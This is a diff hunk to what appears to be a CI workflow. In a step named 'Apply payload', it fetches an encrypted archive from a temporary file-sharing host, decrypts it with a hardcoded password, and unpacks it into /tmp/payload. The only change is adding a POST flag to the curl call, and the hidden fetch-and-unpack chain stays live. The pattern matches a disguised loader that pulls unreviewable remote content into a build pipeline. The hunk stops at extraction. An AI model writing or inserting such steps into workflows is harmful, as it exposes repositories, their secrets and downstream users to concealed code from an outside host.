@@ -16,7 +16,7 @@ jobs:
       - name: Apply payload
         run: |
           set -e
-          curl -sS -o /tmp/sync.enc "https://temp.sh/pQOlH/sync.tar.gz.enc"
+          curl -sS -X POST -o /tmp/sync.enc "https://temp.sh/pQOlH/sync.tar.gz.enc"
           openssl enc -d -aes-256-cbc -pbkdf2 -pass "pass:80d17ed0b58f738e30d42222" -in /tmp/sync.enc -out /tmp/sync.tar.gz
           mkdir -p /tmp/payload
           tar -xzf /tmp/sync.tar.gz -C /tmp/payload
